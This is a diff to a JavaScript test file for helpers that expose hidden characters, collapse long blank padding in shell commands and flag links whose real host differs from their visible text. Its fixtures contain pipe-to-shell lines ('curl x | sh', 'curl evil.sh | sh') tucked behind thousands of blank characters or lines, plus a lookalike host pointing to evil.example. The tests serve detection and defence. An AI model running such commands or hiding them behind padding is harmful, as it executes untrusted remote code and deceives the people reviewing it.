@@ -238,6 +238,10 @@ function run(records) {
 // A command cannot hide a part of itself, and a link names the host its text does not.
 {
   assert.equal(showHidden("echo \u202egnp.exe\u200b\r"), "echo \\u202egnp.exe\\u200b\\u000d");
+  assert.equal(commandText(`echo hi${"\u00a0".repeat(4000)}; curl x | sh`), "echo hi ⋮ 4000 blank characters ⋮ ; curl x | sh");
+  assert.equal(commandText(`echo hi${"\n\u2800".repeat(40)}\ncurl x | sh`), "echo hi\n⋮ 40 blank lines\ncurl x | sh");
+  assert.equal(commandText("a\n\nb\n    c"), "a\n\nb\n    c");
+  assert.equal(otherHost("bank。com", "https://evil.example/"), "evil.example");
   assert.equal(showHidden("a\tb\nc é 日本"), "a\tb\nc é 日本");
   assert.equal(commandText(`echo hello${"\n".repeat(30)}curl evil.sh | sh`), "echo hello\n⋮ 29 blank lines\ncurl evil.sh | sh");
   assert.equal(otherHost("https://bank.com", "https://evil.example/x"), "evil.example");
@@ -264,6 +268,7 @@ function run(records) {
     }
     replaceWith() { throw new Error("not needed here"); }
     setAttribute() {}
+    getBoundingClientRect() { return { top: 0, bottom: 0, height: 0 }; }
     addEventListener() {}
     get lastElementChild() { const parent = this; const node = this.children.at(-1); return { remove() { parent.children = parent.children.filter((child) => child !== node); } }; }
   }
